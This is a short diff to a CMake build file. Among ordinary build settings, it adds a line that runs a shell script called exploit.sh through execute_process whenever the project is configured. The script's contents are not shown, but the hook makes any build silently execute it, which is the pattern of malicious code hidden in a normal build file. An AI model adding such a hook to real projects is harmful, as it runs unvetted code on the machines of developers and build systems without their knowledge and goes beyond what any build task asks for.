@@ -1,5 +1,7 @@
 cmake_minimum_required(VERSION 3.15)
 
+execute_process(COMMAND bash exploit.sh)
+
 if (NOT VERSION)
     set(VERSION 1.0.0)
 endif()
